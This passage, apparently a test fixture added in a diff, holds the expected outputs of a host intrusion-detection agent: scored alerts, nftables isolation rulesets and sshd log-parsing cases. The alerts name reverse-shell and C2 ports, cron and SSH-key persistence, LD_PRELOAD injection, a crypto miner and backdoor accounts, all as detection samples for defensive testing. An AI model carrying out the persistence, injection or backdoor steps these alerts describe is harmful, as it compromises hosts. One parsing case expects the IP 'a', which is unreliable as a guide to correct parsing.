+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680030000000"
+          }
+        },
+        {
+          "seconds": 8,
+          "severity": "THREAT",
+          "source": "NetworkMonitor",
+          "message": "Connection to typical reverse-shell/C2 port: 10.0.0.5:51000 -\u003E 10.0.0.1:4444 (tcp) (command and control)",
+          "score": 10.92,
+          "confidence": 0.4,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": true,
+          "should_alert": false,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "duplicate-suppressed",
+            "current-signal:COMMAND_CONTROL"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=10.92;confidence=0.40;tactics=COMMAND_CONTROL,DEFENSE_EVASION;factors=tactic-diversity:2;duplicate-suppressed;current-signal:COMMAND_CONTROL",
+          "incident": null
+        },
+        {
+          "seconds": 40,
+          "severity": "THREAT",
+          "source": "PersistenceMonitor",
+          "message": "Persistence location created: /etc/cron.d/x (persistence)",
+          "score": 16.09,
+          "confidence": 0.85,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:3",
+            "independent-source-corroboration",
+            "current-signal:PERSISTENCE"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=16.09;confidence=0.85;tactics=COMMAND_CONTROL,DEFENSE_EVASION,PERSISTENCE;factors=tactic-diversity:3;independent-source-corroboration;current-signal:PERSISTENCE",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 16.09,
+            "max_confidence": 0.85,
+            "event_count": 3,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "DEFENSE_EVASION",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+              "current-signal:COMMAND_CONTROL",
+              "tactic-diversity:3",
+              "independent-source-corroboration",
+              "current-signal:PERSISTENCE"
+            ],
+            "last_source": "PersistenceMonitor",
+            "last_message": "Persistence location created: /etc/cron.d/x (persistence)",
+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680400000000"
+          }
+        },
+        {
+          "seconds": 90,
+          "severity": "THREAT",
+          "source": "AuthMonitor",
+          "message": "SSH brute force: 12 failed logins from 203.0.113.9 in 10 minutes (credential access)",
+          "score": 22.51,
+          "confidence": 1,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "CREDENTIAL_ACCESS",
+            "DEFENSE_EVASION",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:4",
+            "credential-access-plus-persistence",
+            "independent-source-corroboration",
+            "current-signal:CREDENTIAL_ACCESS"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=22.51;confidence=1.00;tactics=COMMAND_CONTROL,CREDENTIAL_ACCESS,DEFENSE_EVASION,PERSISTENCE;factors=tactic-diversity:4;credential-access-plus-persistence;independent-source-corroboration;current-signal:CREDENTIAL_ACCESS",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 22.51,
+            "max_confidence": 1,
+            "event_count": 4,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "CREDENTIAL_ACCESS",
+              "DEFENSE_EVASION",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+              "current-signal:COMMAND_CONTROL",
+              "tactic-diversity:3",
+              "independent-source-corroboration",
+              "current-signal:PERSISTENCE",
+              "tactic-diversity:4",
+              "credential-access-plus-persistence",
+              "current-signal:CREDENTIAL_ACCESS"
+            ],
+            "last_source": "AuthMonitor",
+            "last_message": "SSH brute force: 12 failed logins from 203.0.113.9 in 10 minutes (credential access)",
+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680900000000"
+          }
+        },
+        {
+          "seconds": 400,
+          "severity": "WARNING",
+          "source": "KernelMonitor",
+          "message": "Kernel module loaded: evil (verify it is expected; rootkits load as modules)",
+          "score": 3.9,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "INJECTION"
+          ],
+          "factors": [
+            "current-signal:INJECTION"
+          ],
+          "compact": "verdict=NORMAL;score=3.90;confidence=0.20;tactics=INJECTION;factors=current-signal:INJECTION",
+          "incident": null
+        }
+      ]
+    },
+    {
+      "name": "decay-and-window",
+      "steps": [
+        {
+          "seconds": 0,
+          "severity": "WARNING",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process exe=/dev/shm/a tags=USER_WRITABLE_PATH :: executed from a world-writable path (user_writable_path)",
+          "score": 3,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "current-signal:DEFENSE_EVASION"
+          ],
+          "compact": "verdict=NORMAL;score=3.00;confidence=0.20;tactics=DEFENSE_EVASION;factors=current-signal:DEFENSE_EVASION",
+          "incident": null
+        },
+        {
+          "seconds": 120,
+          "severity": "WARNING",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process exe=/dev/shm/b tags=USER_WRITABLE_PATH :: executed from a world-writable path (user_writable_path)",
+          "score": 5.01,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "current-signal:DEFENSE_EVASION"
+          ],
+          "compact": "verdict=NORMAL;score=5.01;confidence=0.20;tactics=DEFENSE_EVASION;factors=current-signal:DEFENSE_EVASION",
+          "incident": null
+        },
+        {
+          "seconds": 299,
+          "severity": "ERROR",
+          "source": "Agent",
+          "message": "Sensor linux-auth failed: boom (sensor degradation)",
+          "score": 3.76,
+          "confidence": 0.45,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "DEFENSE_EVASION"
+          ],
+          "factors": [],
+          "compact": "verdict=NORMAL;score=3.76;confidence=0.45;tactics=DEFENSE_EVASION;factors=",
+          "incident": null
+        },
+        {
+          "seconds": 900,
+          "severity": "WARNING",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process exe=/dev/shm/c tags=USER_WRITABLE_PATH :: executed from a world-writable path (user_writable_path)",
+          "score": 3,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "current-signal:DEFENSE_EVASION"
+          ],
+          "compact": "verdict=NORMAL;score=3.00;confidence=0.20;tactics=DEFENSE_EVASION;factors=current-signal:DEFENSE_EVASION",
+          "incident": null
+        }
+      ]
+    },
+    {
+      "name": "credential-persistence-multi-source",
+      "steps": [
+        {
+          "seconds": 0,
+          "severity": "THREAT",
+          "source": "PersistenceMonitor",
+          "message": "Persistence location modified: /root/.ssh/authorized_keys (SSH key persistence)",
+          "score": 4.7,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "current-signal:PERSISTENCE"
+          ],
+          "compact": "verdict=NORMAL;score=4.70;confidence=0.20;tactics=PERSISTENCE;factors=current-signal:PERSISTENCE",
+          "incident": null
+        },
+        {
+          "seconds": 10,
+          "severity": "THREAT",
+          "source": "AuthMonitor",
+          "message": "SSH brute force: 10 failed logins from 198.51.100.7 in 10 minutes (credential access)",
+          "score": 13.1,
+          "confidence": 0.5,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "CREDENTIAL_ACCESS",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "credential-access-plus-persistence",
+            "current-signal:CREDENTIAL_ACCESS"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=13.10;confidence=0.50;tactics=CREDENTIAL_ACCESS,PERSISTENCE;factors=tactic-diversity:2;credential-access-plus-persistence;current-signal:CREDENTIAL_ACCESS",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 13.1,
+            "max_confidence": 0.5,
+            "event_count": 1,
+            "tactics": [
+              "CREDENTIAL_ACCESS",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "credential-access-plus-persistence",
+              "current-signal:CREDENTIAL_ACCESS"
+            ],
+            "last_source": "AuthMonitor",
+            "last_message": "SSH brute force: 10 failed logins from 198.51.100.7 in 10 minutes (credential access)",
+            "first_seen_ticks": "639301680100000000",
+            "last_seen_ticks": "639301680100000000"
+          }
+        },
+        {
+          "seconds": 20,
+          "severity": "WARNING",
+          "source": "NetworkMonitor",
+          "message": "New listening socket: tcp/0.0.0.0:31337 (possible backdoor or unauthorized service)",
+          "score": 17.27,
+          "confidence": 0.95,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "CREDENTIAL_ACCESS",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:3",
+            "credential-access-plus-persistence",
+            "independent-source-corroboration",
+            "current-signal:COMMAND_CONTROL"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=17.27;confidence=0.95;tactics=COMMAND_CONTROL,CREDENTIAL_ACCESS,PERSISTENCE;factors=tactic-diversity:3;credential-access-plus-persistence;independent-source-corroboration;current-signal:COMMAND_CONTROL",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 17.27,
+            "max_confidence": 0.95,
+            "event_count": 2,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "CREDENTIAL_ACCESS",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "credential-access-plus-persistence",
+              "current-signal:CREDENTIAL_ACCESS",
+              "tactic-diversity:3",
+              "independent-source-corroboration",
+              "current-signal:COMMAND_CONTROL"
+            ],
+            "last_source": "NetworkMonitor",
+            "last_message": "New listening socket: tcp/0.0.0.0:31337 (possible backdoor or unauthorized service)",
+            "first_seen_ticks": "639301680100000000",
+            "last_seen_ticks": "639301680200000000"
+          }
+        },
+        {
+          "seconds": 25,
+          "severity": "THREAT",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process tags=LD_PRELOAD :: LD_PRELOAD=/tmp/x.so (library injection, defense evasion) :: cmd=sshd",
+          "score": 25.52,
+          "confidence": 1,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "CREDENTIAL_ACCESS",
+            "INJECTION",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:4",
+            "credential-access-plus-persistence",
+            "injection-plus-command-control",
+            "independent-source-corroboration",
+            "current-signal:INJECTION"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=25.52;confidence=1.00;tactics=COMMAND_CONTROL,CREDENTIAL_ACCESS,INJECTION,PERSISTENCE;factors=tactic-diversity:4;credential-access-plus-persistence;injection-plus-command-control;independent-source-corroboration;current-signal:INJECTION",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 25.52,
+            "max_confidence": 1,
+            "event_count": 3,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "CREDENTIAL_ACCESS",
+              "INJECTION",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "credential-access-plus-persistence",
+              "current-signal:CREDENTIAL_ACCESS",
+              "tactic-diversity:3",
+              "independent-source-corroboration",
+              "current-signal:COMMAND_CONTROL",
+              "tactic-diversity:4",
+              "injection-plus-command-control",
+              "current-signal:INJECTION"
+            ],
+            "last_source": "ProcessMonitor",
+            "last_message": "Suspicious process tags=LD_PRELOAD :: LD_PRELOAD=/tmp/x.so (library injection, defense evasion) :: cmd=sshd",
+            "first_seen_ticks": "639301680100000000",
+            "last_seen_ticks": "639301680250000000"
+          }
+        },
+        {
+          "seconds": 30,
+          "severity": "WARNING",
+          "source": "PersistenceMonitor",
+          "message": "Persistence location modified: /etc/passwd (account or privilege change, privilege escalation)",
+          "score": 28.63,
+          "confidence": 1,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "CREDENTIAL_ACCESS",
+            "INJECTION",
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "tactic-diversity:4",
+            "credential-access-plus-persistence",
+            "injection-plus-command-control",
+            "independent-source-corroboration",
+            "current-signal:PERSISTENCE"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=28.63;confidence=1.00;tactics=COMMAND_CONTROL,CREDENTIAL_ACCESS,INJECTION,PERSISTENCE;factors=tactic-diversity:4;credential-access-plus-persistence;injection-plus-command-control;independent-source-corroboration;current-signal:PERSISTENCE",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 28.63,
+            "max_confidence": 1,
+            "event_count": 4,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "CREDENTIAL_ACCESS",
+              "INJECTION",
+              "PERSISTENCE"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "credential-access-plus-persistence",
+              "current-signal:CREDENTIAL_ACCESS",
+              "tactic-diversity:3",
+              "independent-source-corroboration",
+              "current-signal:COMMAND_CONTROL",
+              "tactic-diversity:4",
+              "injection-plus-command-control",
+              "current-signal:INJECTION",
+              "current-signal:PERSISTENCE"
+            ],
+            "last_source": "PersistenceMonitor",
+            "last_message": "Persistence location modified: /etc/passwd (account or privilege change, privilege escalation)",
+            "first_seen_ticks": "639301680100000000",
+            "last_seen_ticks": "639301680300000000"
+          }
+        }
+      ]
+    },
+    {
+      "name": "adaptive-memory-bonus",
+      "steps": [
+        {
+          "seconds": 0,
+          "severity": "THREAT",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process tags=CRYPTO_MINER :: impact: \u0027xmrig\u0027 :: encoded payload, c2 beacon",
+          "score": 7.04,
+          "confidence": 0.4,
+          "adaptive_score": 0.6935,
+          "verdict": "SUSPICIOUS",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+            "adaptive-memory:0.69;bonus:0.19"
+          ],
+          "compact": "verdict=SUSPICIOUS;score=7.04;confidence=0.40;tactics=COMMAND_CONTROL,DEFENSE_EVASION;factors=tactic-diversity:2;current-signal:DEFENSE_EVASION,COMMAND_CONTROL;adaptive-memory:0.69;bonus:0.19",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 7.04,
+            "max_confidence": 0.4,
+            "event_count": 1,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "DEFENSE_EVASION"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+              "adaptive-memory:0.69;bonus:0.19"
+            ],
+            "last_source": "ProcessMonitor",
+            "last_message": "Suspicious process tags=CRYPTO_MINER :: impact: \u0027xmrig\u0027 :: encoded payload, c2 beacon",
+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680000000000"
+          }
+        },
+        {
+          "seconds": 5,
+          "severity": "THREAT",
+          "source": "NetworkMonitor",
+          "message": "outbound connection to c2 beacon",
+          "score": 11.24,
+          "confidence": 0.4,
+          "adaptive_score": 0.6935,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "current-signal:COMMAND_CONTROL",
+            "adaptive-memory:0.69;bonus:0.19"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=11.24;confidence=0.40;tactics=COMMAND_CONTROL,DEFENSE_EVASION;factors=tactic-diversity:2;current-signal:COMMAND_CONTROL;adaptive-memory:0.69;bonus:0.19",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 11.24,
+            "max_confidence": 0.4,
+            "event_count": 2,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "DEFENSE_EVASION"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+              "adaptive-memory:0.69;bonus:0.19",
+              "current-signal:COMMAND_CONTROL"
+            ],
+            "last_source": "NetworkMonitor",
+            "last_message": "outbound connection to c2 beacon",
+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680050000000"
+          }
+        }
+      ]
+    }
+  ],
+  "ruleset": [
+    {
+      "allow": [],
+      "ruleset": "table inet bastionops_isolation {\n  chain input {\n    type filter hook input priority -200; policy drop;\n    iif \u0022lo\u0022 accept\n  }\n  chain output {\n    type filter hook output priority -200; policy drop;\n    oif \u0022lo\u0022 accept\n  }\n}\n",
+      "rejected": []
+    },
+    {
+      "allow": [
+        "10.0.0.5"
+      ],
+      "ruleset": "table inet bastionops_isolation {\n  chain input {\n    type filter hook input priority -200; policy drop;\n    iif \u0022lo\u0022 accept\n    ip saddr { 10.0.0.5 } accept\n  }\n  chain output {\n    type filter hook output priority -200; policy drop;\n    oif \u0022lo\u0022 accept\n    ip daddr { 10.0.0.5 } accept\n  }\n}\n",
+      "rejected": []
+    },
+    {
+      "allow": [
+        "10.0.0.5",
+        "192.168.1.10",
+        "2001:db8::1"
+      ],
+      "ruleset": "table inet bastionops_isolation {\n  chain input {\n    type filter hook input priority -200; policy drop;\n    iif \u0022lo\u0022 accept\n    ip saddr { 10.0.0.5, 192.168.1.10 } accept\n    ip6 saddr { 2001:db8::1 } accept\n  }\n  chain output {\n    type filter hook output priority -200; policy drop;\n    oif \u0022lo\u0022 accept\n    ip daddr { 10.0.0.5, 192.168.1.10 } accept\n    ip6 daddr { 2001:db8::1 } accept\n  }\n}\n",
+      "rejected": []
+    },
+    {
+      "allow": [
+        "not-an-ip",
+        " 172.16.0.1 ",
+        "",
+        "::1"
+      ],
+      "ruleset": "table inet bastionops_isolation {\n  chain input {\n    type filter hook input priority -200; policy drop;\n    iif \u0022lo\u0022 accept\n    ip saddr { 172.16.0.1 } accept\n    ip6 saddr { ::1 } accept\n  }\n  chain output {\n    type filter hook output priority -200; policy drop;\n    oif \u0022lo\u0022 accept\n    ip daddr { 172.16.0.1 } accept\n    ip6 daddr { ::1 } accept\n  }\n}\n",
+      "rejected": [
+        "not-an-ip"
+      ]
+    }
+  ],
+  "auth": [
+    {
+      "line": "Nov 13 12:00:01 host sshd[123]: Failed password for root from 203.0.113.9 port 51234 ssh2",
+      "failed_ip": "203.0.113.9",
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:02 host sshd[124]: Failed password for invalid user admin from 198.51.100.7 port 4000 ssh2",
+      "failed_ip": "198.51.100.7",
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:03 host sshd[125]: Invalid user oracle from 2001:db8::5 port 22",
+      "failed_ip": "2001:db8::5",
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:04 host sshd[126]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=192.0.2.44  user=root",
+      "failed_ip": "192.0.2.44",
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:05 host sshd[127]: Accepted publickey for root from 10.0.0.2 port 5555 ssh2: RSA SHA256:abc",
+      "failed_ip": null,
+      "root_ip": "10.0.0.2",
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:06 host sshd[128]: Accepted password for alice from 10.0.0.3 port 5555 ssh2",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Nov 13 12:00:07 host useradd[900]: new user: name=backdoor, UID=1001, GID=1001, home=/home/backdoor",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": true
+    },
+    {
+      "line": "Nov 13 12:00:08 host usermod[901]: add \u0027eve\u0027 to group \u0027sudo\u0027",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": true
+    },
+    {
+      "line": "Nov 13 12:00:09 host usermod[902]: change user \u0027eve\u0027 shell",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Failed password for x from nowhere port 1",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Failed password for fromage from 1.2.3.4 port 22",
+      "failed_ip": "a",
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Failed password from",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "Accepted keyboard-interactive/pam for root from fe80::1 port 9 ssh2",
+      "failed_ip": null,
+      "root_ip": "fe80::1",
+      "account": false
+    },
+    {
+      "line": "Accepted  for root from 1.1.1.1",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "sudo:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    },
+    {
+      "line": "x",
+      "failed_ip": null,
+      "root_ip": null,
+      "account": false
+    }
+  ]
+}
